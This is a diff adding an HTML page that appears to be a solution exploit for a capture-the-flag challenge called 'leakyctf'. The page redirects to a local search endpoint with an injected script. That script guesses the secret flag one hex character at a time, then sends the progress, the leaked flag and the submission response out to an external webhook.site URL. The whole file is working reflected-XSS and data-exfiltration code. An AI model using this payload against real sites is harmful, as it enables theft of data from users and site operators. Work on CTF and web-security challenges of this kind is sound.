@@ -1,0 +1,14 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <script>
+        const webhook = "https://webhook.site/6a1681ab-4a1b-4bea-8f09-8e6edda72922";
+        
+        const xss = `(async()=>{fetch("${webhook}?step=xss_executed");try{const c="0123456789abcdef";let f="leakyctf{";for(let i=0;i<8;i++){for(let x of c){const r=await fetch("/search?flag="+f+x);if(!(await r.text()).includes("not found")){f+=x;break}}}f+="}";fetch("${webhook}?leaked="+btoa(f));const res=await fetch("/submit_flag?flag="+f);fetch("${webhook}?final="+btoa(await res.text()))}catch(e){fetch("${webhook}?err="+btoa(e.message))}})()`;
+
+        const target = "http://localhost:5000/search?flag=" + encodeURIComponent("<script>" + xss + "<\/script>");
+
+        window.location.href = target;
+    </script>
+</body>
+</html>
